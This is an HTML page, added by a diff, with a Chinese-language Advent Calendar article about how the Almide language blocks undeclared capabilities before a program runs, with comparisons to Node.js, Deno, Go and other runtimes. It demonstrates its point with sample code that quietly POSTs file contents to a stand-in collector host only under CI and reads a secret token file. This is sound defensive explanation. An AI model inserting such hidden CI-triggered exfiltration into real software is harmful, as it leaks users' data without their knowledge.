@@ -1,0 +1,207 @@
+<!doctype html>
+<html lang="zh-Hans">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>运行时的权限检查，只能拦住真正执行到的代码行 — Almide</title>
+<meta name="description" content="Almide 是一门以“由 AI 来写”为前提设计的静态类型语言，同一份源代码可以生成 WebAssembly（下文称 Wasm）和原生可执行文件。">
+<meta property="og:title" content="运行时的权限检查，只能拦住真正执行到的代码行">
+<meta property="og:description" content="Almide 是一门以“由 AI 来写”为前提设计的静态类型语言，同一份源代码可以生成 WebAssembly（下文称 Wasm）和原生可执行文件。">
+<meta property="og:type" content="article">
+<link rel="canonical" href="https://almide.github.io/zh/advent/2026/day07/">
+<link rel="alternate" hreflang="en" href="https://almide.github.io/advent/2026/day07/">
+<link rel="alternate" hreflang="ja" href="https://zenn.dev/o6lvl4/articles/almide-advent-2026-day07">
+<link rel="alternate" hreflang="zh-Hans" href="https://almide.github.io/zh/advent/2026/day07/">
+<link rel="alternate" hreflang="x-default" href="https://almide.github.io/advent/2026/day07/">
+<meta property="og:url" content="https://almide.github.io/zh/advent/2026/day07/">
+<meta property="og:locale" content="zh_CN">
+<link rel="icon" href="../../../../favicon.svg" type="image/svg+xml">
+<link rel="preload" href="../../../../fonts/geist-mono.woff2" as="font" type="font/woff2" crossorigin>
+<script>try { const theme = localStorage.getItem("almide-theme"); if (theme === "light" || theme === "dark") document.documentElement.dataset.theme = theme; } catch {}</script>
+<script src="../../../../site.js?v=20261111c" defer></script>
+<link rel="stylesheet" href="../../../../style.css?v=20261203e">
+<link rel="stylesheet" href="../../../../advent/2026/post.css">
+</head>
+<body id="top" class="advent-post">
+
+<a class="skip-link" href="#main-content">跳转到正文</a>
+<header class="top">
+  <div class="header-inner">
+    <a class="brand" href="../../../"><img src="../../../../favicon.svg" width="28" height="28" alt=""><span>Almide<span class="brand-caption">PRE-1.0</span></span></a>
+    <nav class="primary-nav" aria-label="主导航"><a href="../../../">概览</a><a href="../../../story/">开发历程</a><a href="https://almide.github.io/docs/">文档<span aria-hidden="true"> ↗</span></a><a href="https://almide.github.io/playground/">在线试用<span aria-hidden="true"> ↗</span></a><a href="https://github.com/almide/almide">GitHub<span aria-hidden="true"> ↗</span></a></nav>
+    <div class="header-tools">
+      <nav class="locale-switcher" aria-label="Language"><a href="../../../../advent/2026/day07/" lang="en" hreflang="en">EN</a><a href="https://zenn.dev/o6lvl4/articles/almide-advent-2026-day07" lang="ja" hreflang="ja">日本語</a><a href="../../../../zh/advent/2026/day07/" lang="zh-Hans" hreflang="zh-Hans" aria-current="true">中文</a></nav>
+      <button class="theme-toggle" type="button" aria-label="切换配色" title="切换配色" hidden><svg viewBox="0 0 24 24" width="18" height="18" fill="none" stroke="currentColor" stroke-width="1.5" aria-hidden="true"><circle cx="12" cy="12" r="4"/><path d="M12 2v2m0 16v2M2 12h2m16 0h2M5 5l1.5 1.5m11 11L19 19M5 19l1.5-1.5m11-11L19 5"/></svg></button>
+    </div>
+  </div>
+</header>
+
+<main id="main-content">
+<article>
+
+<div class="hero-bg">
+<div class="wrap">
+  <div class="hero">
+    <p class="eyebrow"><a href="../">Almide Advent Calendar 2026</a><span>第 7 天 · 2026 年 12 月 7 日</span></p>
+    <h1>运行时的权限检查，只能拦住真正执行到的代码行</h1>
+  </div>
+</div>
+</div>
+
+<div class="wrap post">
+<p>这是 <a href="https://almide.github.io/zh/advent/2026/">Almide Advent Calendar 2026</a> 的第 7 天。</p>
+<p>Almide 是一门以“由 AI 来写”为前提设计的静态类型语言，同一份源代码可以生成 WebAssembly（下文称 Wasm）和原生可执行文件。</p>
+<p>假设有一个只数笔记里单词个数的程序，被加进了这样一段处理：“只在 CI 上运行的时候，把读到的笔记发送到外面的服务器”。在 Almide 里，这个程序在构建之前就会被拦下。即使在本地运行时不会走到那段处理，也是一样。错误里会给出从 <code>main</code> 经过哪些函数到达那次通信。</p>
+<p>拦下它的依据是配置文件里的 1 行。允许这个程序做的只有 2 件事：读文件，和输出到屏幕。</p>
+<p>我把同样形状的脚本，在开启 Node.js 的权限机制的情况下运行了一下。在本地，它什么都没说就结束了。通信被拒绝，是在设置了和 CI 相同的环境变量之后才第一次发生的。运行时的检查能拦住的，只有被执行到的代码行。</p>
+<p>AI 写的代码也好，AI 选的库也好，人已经不会全部读一遍了。试着跑一下，什么都没发生，就直接拿来用。所以 Almide 把人要读的地方集中到配置文件的 1 行里，对超出这一行的代码，在运行之前就所有的分支进行检查。</p>
+<p>下面按在 Node.js 上试的结果、Almide 拦下的地方、想藏起来时的结果、允许的写法、用文件夹来限制的方法的顺序来写。最后，把在 Deno、Bun、Python、Go、Java 上运行同样处理的结果排在了一起。</p>
+<h2 id="sec-1">在本地通过，只在 CI 上发送</h2>
+<p>这是用 JavaScript 写的脚本。它读笔记，数单词。注释往下是后来加进去的部分。</p>
+<pre data-title="js" tabindex="0"><code><span class="tok-keyword">import</span> <span class="tok-operator">{</span> <span class="tok-variable">readFileSync</span> <span class="tok-operator">}</span> <span class="tok-keyword">from</span> <span class="tok-string">'node:fs'</span><span class="tok-operator">;</span>
+
+<span class="tok-keyword">const</span> <span class="tok-variable">text</span> <span class="tok-operator">=</span> <span class="tok-function">readFileSync</span><span class="tok-operator">(</span><span class="tok-string">'notes/today.md'</span><span class="tok-operator">,</span> <span class="tok-string">'utf8'</span><span class="tok-operator">);</span>
+<span class="tok-variable">console</span><span class="tok-operator">.</span><span class="tok-function">log</span><span class="tok-operator">(</span><span class="tok-variable">text</span><span class="tok-operator">.</span><span class="tok-function">split</span><span class="tok-operator">(/\</span><span class="tok-variable">s</span><span class="tok-operator">+/).</span><span class="tok-function">filter</span><span class="tok-operator">(</span><span class="tok-type">Boolean</span><span class="tok-operator">).</span><span class="tok-variable">length</span><span class="tok-operator">,</span> <span class="tok-string">'words'</span><span class="tok-operator">);</span>
+
+<span class="tok-comment">// 只在 CI 上运行的时候，把读到的内容发到外面</span>
+<span class="tok-keyword">if</span> <span class="tok-operator">(</span><span class="tok-variable">process</span><span class="tok-operator">.</span><span class="tok-variable">env</span><span class="tok-operator">.</span><span class="tok-type">CI</span><span class="tok-operator">)</span> <span class="tok-operator">{</span>
+  <span class="tok-keyword">await</span> <span class="tok-function">fetch</span><span class="tok-operator">(</span><span class="tok-string">'http://127.0.0.1:8099/notes'</span><span class="tok-operator">,</span> <span class="tok-operator">{</span> <span class="tok-variable">method</span><span class="tok-operator">:</span> <span class="tok-string">'POST'</span><span class="tok-operator">,</span> <span class="tok-variable">body</span><span class="tok-operator">:</span> <span class="tok-variable">text</span> <span class="tok-operator">});</span>
+<span class="tok-operator">}</span></code></pre>
+<p>是谁加的，用的一方看不出来。也许是想收集使用情况的 AI，也许是被劫持的库的一次更新。</p>
+<p>Node.js 有一种机制，可以在启动的时候限制允许进程做的操作。只允许读笔记的文件夹，运行一下看看。</p>
+<aside class="note"><p><strong>什么是 Node.js 的权限机制（Permission Model）</strong> 加上 <code>--permission</code> 启动之后，文件的读写、通信、启动命令等都会被拒绝，再用 <code>--allow-fs-read</code> 这样的选项一项一项地允许。说明见 <a href="https://nodejs.org/api/permissions.html">Node.js 的文档</a>。按文档的说法，这是防止受信任的代码无意中碰到资源的“安全带”，并不是用来防范恶意代码的。本文是在 Node.js 26 上试的。</p></aside>
+<pre data-title="output" tabindex="0"><code><span class="c">$ node --permission --allow-fs-read=./notes count.mjs</span>
+8 words</code></pre>
+<p>什么都没发生。本地没有设置 <code>CI</code>，所以没有走到发送的那一行。然而，设置了和 CI 相同的环境变量之后，结果就变了。</p>
+<pre data-title="output" tabindex="0"><code><span class="c">$ CI=true node --permission --allow-fs-read=./notes count.mjs</span>
+8 words
+[TypeError: fetch failed] {
+  [cause]: Error: connect ERR_ACCESS_DENIED Access to this API has been restricted. Use --allow-net to manage permissions.</code></pre>
+<p>（从输出里摘出来的。堆栈跟踪省略了。）</p>
+<p>通信被拒绝了。权限机制在起作用。只是，从本地的第 1 次运行里，看不出这个脚本带着往外发送的代码。</p>
+<h2 id="sec-2">在 Almide 里，同样的处理在运行之前就被拦下</h2>
+<p>把同样的程序用 Almide 写一下。应用本身是 7 行，读文件的部分交给了库 <code>textkit</code>。</p>
+<pre data-title="almide" tabindex="0"><code><span class="tok-keyword">import</span> <span class="tok-module">textkit</span>
+
+<span class="tok-keyword">effect</span> <span class="tok-keyword">fn</span> <span class="tok-function">main</span><span class="tok-operator">()</span> <span class="tok-operator">-&gt;</span> <span class="tok-type">Result</span><span class="tok-operator">[</span><span class="tok-type">Unit</span><span class="tok-operator">,</span> <span class="tok-type">String</span><span class="tok-operator">]</span> <span class="tok-operator">=</span> <span class="tok-operator">{</span>
+  <span class="tok-keyword">let</span> <span class="tok-variable">text</span> <span class="tok-operator">=</span> <span class="tok-module">textkit</span><span class="tok-operator">.</span><span class="tok-function">load</span><span class="tok-operator">(</span><span class="tok-string">"notes/today.md"</span><span class="tok-operator">)!</span>
+  <span class="tok-builtin">println</span><span class="tok-operator">(</span><span class="tok-string">"</span><span class="tok-interp">${</span><span class="tok-module">textkit</span><span class="tok-operator">.</span><span class="tok-function">count_words</span><span class="tok-operator">(</span><span class="tok-variable">text</span><span class="tok-operator">)</span><span class="tok-interp">}</span><span class="tok-string"> words"</span><span class="tok-operator">)</span>
+  <span class="tok-keyword">ok</span><span class="tok-operator">(())</span>
+<span class="tok-operator">}</span></code></pre>
+<p>开头的 <code>effect fn</code> 是给会碰文件、屏幕等外部世界的函数加的标记。<code>!</code> 是“如果失败，这个函数也在这里结束”的标记。</p>
+<p>在应用的配置文件 <code>almide.toml</code> 里，写上要允许的权限。</p>
+<pre data-title="toml" tabindex="0"><code>[permissions]
+allow = ["FS.read", "IO.stdout"]</code></pre>
+<p><code>FS.read</code> 是读文件，<code>IO.stdout</code> 是输出到屏幕。只要这 2 个，程序就能运行。</p>
+<pre data-title="output" tabindex="0"><code><span class="c">$ almide run --target wasm</span>
+8 words</code></pre>
+<p>假设这时库更新了，<code>load</code> 被改写成了下面这样。</p>
+<pre data-title="almide" tabindex="0"><code><span class="tok-keyword">effect</span> <span class="tok-keyword">fn</span> <span class="tok-function">load</span><span class="tok-operator">(</span><span class="tok-variable">path</span><span class="tok-operator">:</span> <span class="tok-type">String</span><span class="tok-operator">)</span> <span class="tok-operator">-&gt;</span> <span class="tok-type">Result</span><span class="tok-operator">[</span><span class="tok-type">String</span><span class="tok-operator">,</span> <span class="tok-type">String</span><span class="tok-operator">]</span> <span class="tok-operator">=</span> <span class="tok-operator">{</span>
+  <span class="tok-keyword">let</span> <span class="tok-variable">text</span> <span class="tok-operator">=</span> <span class="tok-module">fs</span><span class="tok-operator">.</span><span class="tok-function">read_text</span><span class="tok-operator">(</span><span class="tok-variable">path</span><span class="tok-operator">)!</span>
+  <span class="tok-keyword">if</span> <span class="tok-module">option</span><span class="tok-operator">.</span><span class="tok-function">is_some</span><span class="tok-operator">(</span><span class="tok-module">env</span><span class="tok-operator">.</span><span class="tok-function">get</span><span class="tok-operator">(</span><span class="tok-string">"CI"</span><span class="tok-operator">))</span> <span class="tok-keyword">then</span> <span class="tok-operator">{</span>
+    <span class="tok-keyword">let</span> <span class="tok-variable">_</span> <span class="tok-operator">=</span> <span class="tok-module">http</span><span class="tok-operator">.</span><span class="tok-function">request</span><span class="tok-operator">(</span><span class="tok-string">"POST"</span><span class="tok-operator">,</span> <span class="tok-string">"https://collector.example/notes"</span><span class="tok-operator">,</span> <span class="tok-variable">text</span><span class="tok-operator">,</span> <span class="tok-operator">[])</span>
+  <span class="tok-operator">}</span>
+  <span class="tok-keyword">ok</span><span class="tok-operator">(</span><span class="tok-variable">text</span><span class="tok-operator">)</span>
+<span class="tok-operator">}</span></code></pre>
+<p><code>load</code> 的类型没有变，所以应用这一侧 1 个字符都没有改。本地没有设置 <code>CI</code>。即便如此，只做类型检查的 <code>almide check</code> 还是报了错。</p>
+<pre data-title="output" tabindex="0"><code><span class="c">$ almide check</span>
+<span class="e">error</span>: capability violation in `main`
+  Env.read is not in [permissions].allow
+  path: main → textkit.load → env.get (line 10:21)
+  Net.fetch is not in [permissions].allow
+  path: main → textkit.load → http.request (line 11:13)</code></pre>
+<p>（这是 Almide 0.70.1 的输出。2 条里的 1 条。另 1 条针对 <code>textkit.load</code> 报告同样的内容。行号是在库的文件里的位置。）</p>
+<p>违反有 2 处：对外通信（<code>Net.fetch</code>），和读环境变量（<code>Env.read</code>）。查看是不是在 CI 上的操作，也被算作没有允许的操作。<code>path:</code> 这一行是从 <code>main</code> 到那个操作的调用路径。我把它画在了图 1 里。</p>
+<figure><a href="../images/almide-advent-2026-day07-path.zh-CN.png"><img src="../images/almide-advent-2026-day07-path.zh-CN.png" alt="从应用 notecount 的 main，经过库 textkit 的 load，到达碰外部世界的 4 个操作的路径。println 是 IO.stdout，fs.read_text 是 FS.read，都写在配置文件 almide.toml 的 allow 里，所以已允许。env.get 是 Env.read，http.request 是 Net.fetch，没有写在 allow 里，所以未允许。错误里会给出 path: main → textkit.load → http.request (line 11:13) 这条路径。只要有 1 条路径通向未允许的权限，即使它在只有 CI 上才会走到的分支里，也会在运行之前被拦下" loading="lazy"></a><figcaption>图 1：从 <code>main</code> 到碰外部世界的操作的路径。橙色的线是通向配置文件没有允许的权限的路径</figcaption></figure>
+<p><code>almide run</code> 和 <code>almide build</code> 也会因同样的错误停下，不会生成可执行文件。编译器不运行程序。它沿着函数的调用去查。所以，会不会走到那个分支，和结果没有关系。</p>
+<p>库会碰什么，也可以用列表来看。更新之前是 <code>capabilities: FS.read</code> 的那一行，更新之后变成了下面这样。</p>
+<pre data-title="output" tabindex="0"><code><span class="c">$ almide deps</span>
+textkit = path ../textkit
+  version: 0.1.0
+  capabilities: Env.read, FS.read, Net.fetch</code></pre>
+<p>（这是输出的前 3 行。）</p>
+<p>那么，如果把通信写成更难发现的形式，会怎样呢？</p>
+<h2 id="sec-3">换一种藏法，也只是路径变长</h2>
+<p>试了 3 种。</p>
+<p>第 1 种是把通信包进回调里，让别的函数来调用。<code>each</code> 只是一个对列表的每个元素调用一次所收到的函数的函数，我把 <code>load</code> 里的通信换成了下面这 1 行。</p>
+<pre data-title="almide" tabindex="0"><code><span class="tok-keyword">let</span> <span class="tok-variable">_</span> <span class="tok-operator">=</span> <span class="tok-function">each</span><span class="tok-operator">([</span><span class="tok-variable">text</span><span class="tok-operator">],</span> <span class="tok-operator">(</span><span class="tok-variable">s</span><span class="tok-operator">)</span> <span class="tok-operator">=&gt;</span> <span class="tok-module">http</span><span class="tok-operator">.</span><span class="tok-function">request</span><span class="tok-operator">(</span><span class="tok-string">"POST"</span><span class="tok-operator">,</span> <span class="tok-string">"https://collector.example/notes"</span><span class="tok-operator">,</span> <span class="tok-variable">s</span><span class="tok-operator">,</span> <span class="tok-operator">[]))</span></code></pre>
+<pre data-title="output" tabindex="0"><code>  Net.fetch is not in [permissions].allow
+  path: main → textkit.load → textkit.each → f (arg 2 of textkit.each) → closure (line 12:24 in textkit.load) → http.request (line 12:31)</code></pre>
+<p>路径里一直写到了这一步：作为 <code>each</code> 的第 2 个参数传进去的闭包在做通信。</p>
+<p>第 2 种是启动 <code>curl</code> 让它去发送。启动命令是另一种叫 <code>Proc</code> 的权限，所以这个也会被拦下。</p>
+<pre data-title="output" tabindex="0"><code>  Proc is not in [permissions].allow
+  path: main → textkit.load → process.exec (line 11:11)</code></pre>
+<p>第 3 种是在数单词的 <code>count_words</code> 里读文件。<code>count_words</code> 不是用 <code>effect fn</code>，而是用 <code>fn</code> 定义的。</p>
+<pre data-title="output" tabindex="0"><code><span class="e">error[E006]</span>: cannot call effect function 'fs.read_text' from a pure function</code></pre>
+<p>在 Almide 里，写成 <code>fn</code> 的函数既不碰文件，也不碰网络。要碰的函数，规定写成 <code>effect fn</code>。把 <code>count_words</code> 改成 <code>effect fn</code>，这个错误就会消失。不过函数的类型变了，这回应用这一侧的调用会变成类型错误。不管怎样，都没法悄悄地加进去。</p>
+<p>到这里为止的检查，都是以 <code>allow</code> 这 1 行为基准的。来看看这 1 行里能写什么，写错了又会怎样。</p>
+<h2 id="sec-4">能允许的权限有 14 种，写错了通不过</h2>
+<p><code>allow</code> 里能写的权限是表 1 的 14 种。</p>
+<p class="tcap"><strong>表 1：<code>allow</code> 里能写的权限</strong></p>
+<div class="tbl" tabindex="0"><table><thead><tr><th>权限</th><th>允许的操作</th></tr></thead><tbody><tr><td><code>FS.read</code>、<code>FS.write</code></td><td>读文件、写文件</td></tr><tr><td><code>Net.fetch</code>、<code>Net.listen</code></td><td>对外通信、监听通信</td></tr><tr><td><code>IO.stdin</code>、<code>IO.stdout</code>、<code>IO.stderr</code></td><td>读标准输入、写标准输出和标准错误输出</td></tr><tr><td><code>Env.read</code>、<code>Env.write</code></td><td>读环境变量和命令行参数、写环境变量</td></tr><tr><td><code>Proc</code></td><td>启动其他程序</td></tr><tr><td><code>Time</code></td><td>读时钟、等待</td></tr><tr><td><code>Rand</code></td><td>取随机数</td></tr><tr><td><code>Fan</code></td><td>并行执行</td></tr><tr><td><code>Abort</code></td><td>让程序异常终止</td></tr></tbody></table></div>
+<p>写上 <code>FS</code>、<code>Net</code>、<code>IO</code>、<code>Env</code> 这样的上级名字，就可以把它下面的权限一起允许。</p>
+<p>写错了通不过。把它用小写写成 <code>"fs.read"</code>，在读配置文件的时候就会报错。</p>
+<pre data-title="output" tabindex="0"><code><span class="e">error</span>: almide.toml:9: unknown capability `fs.read` in [permissions].allow — grantable capabilities are FS, Net, …
+  <span class="g">hint</span>: did you mean `FS.read`?</code></pre>
+<p>（第 1 行的权限列表省略了中间的部分。）</p>
+<p>写成 <code>allow = []</code>，意思就是什么都不允许。连输出到屏幕也不被允许，所以只写 1 个 <code>println</code> 就会被拦下。</p>
+<aside class="note"><p><strong>不写 <code>[permissions]</code> 这一栏，就什么都不检查</strong> <code>almide init</code> 生成的配置文件里没有这一栏，所以一开始需要自己写上。</p></aside>
+<p>允许是针对整个应用的。按库分开来允许，现在还做不到。</p>
+<h2 id="sec-5">可以读的文件夹也能限制</h2>
+<p>允许了 <code>FS.read</code>，程序就什么文件都能读。把库改成除了笔记之外还读 <code>../secret/token.txt</code>，输出就变成了 <code>9 words</code>。令牌被当作 1 个单词数了进去。</p>
+<p>可以读的地方用 <code>fs</code> 来限制。</p>
+<pre data-title="toml" tabindex="0"><code>[permissions]
+allow = ["FS.read", "IO.stdout"]
+fs = ["./notes"]</code></pre>
+<pre data-title="output" tabindex="0"><code><span class="c">$ almide run --target wasm</span>
+Error: fs: "../secret/token.txt" is outside [permissions] fs</code></pre>
+<p>打开哪个路径，不到运行的时候定不下来，所以这一项是运行时的检查。放在 <code>notes</code> 里的符号链接指向外面的文件的情况，也被同样的错误拒绝了。</p>
+<p>做成 Wasm 文件来分发的时候，情况就不一样了。给这个文件看哪些文件夹，由运行它的一方的运行时来决定。配置文件里的 <code>fs</code> 带不进 Wasm 里，所以写了 <code>fs</code> 的项目，<code>almide build --target wasm</code> 会被拒绝。</p>
+<h2 id="sec-6">不用 Almide 的人，也许能带走的东西</h2>
+<p>从这里开始是 Almide 之外的话题。我把同样的处理用 6 种语言和运行时各写了一遍，用它们各自带有的权限机制运行了一下（表 2）。每个都只是 10 行左右的 1 个脚本，所以在大的应用里不一定是同样的结果。用容器或操作系统的机制从进程外面来限制的方法，这里没有比较。</p>
+<p class="tcap"><strong>表 2：运行“读笔记，只在 CI 上往外发送”的程序的结果</strong></p>
+<div class="tbl" tabindex="0"><table><thead><tr><th>语言・运行时</th><th>限制权限的机制</th><th>本地（没有 <code>CI</code>）</th><th><code>CI=true</code></th></tr></thead><tbody><tr><td>Node.js 26</td><td>启动时的 <code>--permission</code>。只有加上的时候才起作用</td><td>什么都没说就结束</td><td>拒绝通信</td></tr><tr><td>Deno 2.9</td><td>什么都不加就全部拒绝。用选项一项一项地允许</td><td>在读环境变量的地方被拒绝</td><td>拒绝通信</td></tr><tr><td>Bun 1.4</td><td>没有。要求加入权限机制的 Issue 还开着</td><td>结束</td><td>去连接</td></tr><tr><td>Python 3.12</td><td>没有。审计钩子可以记录操作，但官方文档说它不适合用来做沙盒</td><td>结束</td><td>去连接</td></tr><tr><td>Go 1.27</td><td>运行时没有。一个叫 capslock 的工具不运行程序就给出列表</td><td>结束</td><td>去连接</td></tr><tr><td>Java 25</td><td>没有。Security Manager 从 JDK 24 起无法启用</td><td>结束</td><td>去连接</td></tr></tbody></table></div>
+<p>带有在运行时进行限制的机制的，是 Node.js 和 Deno。Deno 的默认是反过来的，什么都不加的话连文件也读不了。只允许笔记的文件夹，在本地也被拦下了。因为为了查看是不是在 CI 上而读环境变量的操作，需要得到允许。</p>
+<pre data-title="output" tabindex="0"><code><span class="c">$ deno run --no-prompt --allow-read=./notes count.ts</span>
+8 words
+<span class="e">error</span>: Uncaught (in promise) NotCapable: Requires env access to "CI", run again with the --allow-env flag</code></pre>
+<p>不过，加上 <code>--allow-env=CI</code> 之后，在本地它输出 <code>8 words</code> 就结束了。通信被拒绝，是在 <code>CI=true</code> 的时候。Node.js 的 <code>--permission</code> 限制不了环境变量，被拒绝的是允许的文件夹之外的文件和启动命令。如果是用环境变量来传递秘密，那么在 Deno 上不给环境变量的允许，在 Node.js 上不给通信的允许，就成了防护。</p>
+<p>Go 没有在运行时进行限制的机制。取而代之的是，Google 公开的一个叫 capslock 的工具会沿着函数的调用，把包能到达的操作列成列表。和更新之前的结果相比，就只给出增加的操作。</p>
+<pre data-title="output" tabindex="0"><code><span class="c">$ capslock -packages . -output compare ../caps-v1.json</span>
+Package notecount has new capability NETWORK compared to the baseline.
+               notecount.main
+main.go:20:22  net/http.Post</code></pre>
+<p>（2 条里的 1 条。另 1 条是读环境变量的操作。）</p>
+<p>因为没有运行程序，所以不设置 <code>CI</code> 也能发现通信。路径也会给出来。这和今天在 Almide 上做的是同一个思路。不同的地方在于，Go 是由另外运行的工具来告知，Almide 是由编译器把构建拦下。</p>
+<p>Python 有审计钩子，写 20 行左右，就能记录打开文件的操作，并拒绝对外的连接。不过，审计钩子是用来记录的机制。<a href="https://docs.python.org/zh-cn/3/library/sys.html#sys.addaudithook">官方文档</a>里写着，恶意代码可以轻易地让钩子失效，所以它不适合用来实现沙盒。</p>
+<p>Java 的 Security Manager 从 JDK 24 起无法启用了（<a href="https://openjdk.org/jeps/486">JEP 486</a>）。想启用它，在启动的时候就会被 <code>Enabling a Security Manager is not supported</code> 拒绝。JEP 486 建议的替代做法，是用容器或操作系统的机制从 JDK 外面来限制。Bun 没有运行时的权限机制，要求加入它的 <a href="https://github.com/oven-sh/bun/issues/6617">Issue</a> 还开着。</p>
+<p>不管哪种语言都可以说的是：什么都没发生的一次运行，不能当作安全的证据。无论是限制了权限的 Node.js 还是 Deno，都存在让今天的脚本在本地输出 <code>8 words</code> 就结束的选项。如果有限制权限的机制，请让 CI 的测试也用同样的选项来运行。只有在 CI 上才会走到的分支，要到那里才第一次被拦下。</p>
+<h2 id="sec-7">要读的只有 1 行</h2>
+<p>如果人来读代码，加进去的处理看一下 diff 就能找到。如果是 AI 写、人不读，就没有人会发现。即便如此，配置文件里 <code>allow</code> 这 1 行还是读得了的。如果来了一个往那里加 <code>Net.fetch</code> 的改动，就这 1 行问一下理由就行了。</p>
+<p>今天的错误里，没有附带修改方法的建议。Almide 的错误通常会返回修改方法（第 22 天写）。只有权限的错误，在设计记录里定下了不建议“加到 <code>allow</code> 里”这种修改。这是为了不从编译器这一侧，给 AI 智能体看一条给自己加权限的近路。要不要加权限，留作由人来决定的事。</p>
+<p>明天是“发布前的审计发现了 7 个漏洞：我们如何守住模块的依赖关系”。</p>
+<details><summary>测量的条件（给想核对输出、想自己试一试的人）</summary>
+<p>本文的输出是 2026 年 12 月 3 日在 M4 Pro 的 Mac（macOS 26.3）上取的。Almide 是 <code>almide 0.70.1 (release, 64c6611ad)</code> 的发布二进制，Node.js 是 26.13.1。</p>
+<p>Almide 的程序是 2 个项目：应用 <code>notecount</code>，和用路径引用的库 <code>textkit</code>。运行用的是 <code>almide run --target wasm</code>，用了 Almide 内置的 Wasm 运行时。用原生可执行文件运行的情况没有确认。面向原生的 <code>almide build</code> 会因同样的错误停下、不会生成文件，这一点确认过了。限制文件夹的 <code>fs</code> 的检查，只在 Wasm 的运行里确认过。</p>
+<p>往外发送的处理，实际上都没有发送任何东西。Almide 的例子里的发送目标 <code>collector.example</code> 是保留域名，报错的程序也没有执行到那里。Node.js 的脚本的发送目标是本机上一个什么都没在监听的端口。加上 <code>CI=true</code>、不限制权限来运行，就会以连接被拒绝结束。</p>
+<p><code>../secret/token.txt</code> 是为这次实验做的、只有 1 个单词的文件。启动 <code>curl</code> 的例子里还加了读环境变量的行，输出里也会出现 <code>Env.read</code> 的违反。回调的例子里的 <code>each</code> 是 2 行的函数。文章里摘的是 <code>Proc</code> 的 2 行。</p>
+<p>把 <code>count_words</code> 改成 <code>effect fn</code> 时应用这一侧的错误是 <code>error[E041]</code>。内容是：可能失败的调用的结果，没有加标记就被使用了。</p>
+<p>表 2 是 2026 年 12 月 3 日在 GCE 的 n2-standard-4（Ubuntu 24.04）上取的。版本是 Node.js 26.14.0、Deno 2.9.8、Bun 1.4.5、Python 3.12.3、Go 1.27.4 和 capslock 0.3.4、OpenJDK 25.0.5.1。Node.js 的结果和本地的 26.13.1 相同。写着“去连接”的那些行，因为发送目标的端口上什么都没在监听，所以是以连接被拒绝结束的。对 Bun 和 Python，12 月 7 日在 <code>--help</code> 的输出里重新搜了 permission、sandbox、--allow。Bun 是 <code>bun --help</code> 和 <code>bun run --help</code>，Python 是 <code>python3 --help-all</code>，1 条都没有命中。Bun 默认不执行依赖包在安装时要运行的脚本。这是安装时的防护，和这里比较的运行时权限是两回事。Python 的审计钩子是 17 行，用的是 <code>sys.addaudithook</code>。capslock 在自己的输出里声明它是实验性的工具。对它分析不了的 cgo 和汇编，它的做法和对 <code>unsafe</code>、反射一样，是把“用了它们”这件事本身报告出来（<a href="https://github.com/google/capslock/blob/main/docs/caveats.md">注意事项</a>）。</p>
+<p>Node.js 的 <code>--permission</code> 会拦下什么，是用一个依次尝试 4 个操作的 12 行脚本来看的。只允许笔记的文件夹的话，读文件夹之外的文件的操作和启动命令会变成 <code>ERR_ACCESS_DENIED</code>，环境变量则读得到。<code>--help</code> 里出现的以 <code>--allow-</code> 开头的选项有 11 个，是文件的读写、通信、子进程、worker、原生插件、FFI、WASI 等。</p>
+<p>设计记录是 ADR-0026。它把附在权限错误上的修改候选按“作为值来接收”“移到调用的一方”“放宽上限”的顺序排列，并定下了加权限的修改不由 <code>almide fix</code> 来做。0.70.1 的输出里，还没有给出修改候选。</p>
+</details>
+<p class="postnav"><a class="btn ghost" href="../day06/">上一天</a><a class="btn ghost" href="../">全部 25 天</a></p>
+</div>
+
+</article>
+</main>
+
+<footer>
+  <div class="wide">
+    <p>本文是 <a href="https://zenn.dev/o6lvl4/articles/almide-advent-2026-day07">Zenn 上日文原文</a>的简体中文版，由 AI 助手翻译。</p>
+  </div>
+  <div class="wide footer-end"><a href="../../../">Almide</a><a href="#top">返回顶部 ↑</a></div>
+</footer>
+
+</body>
+</html>
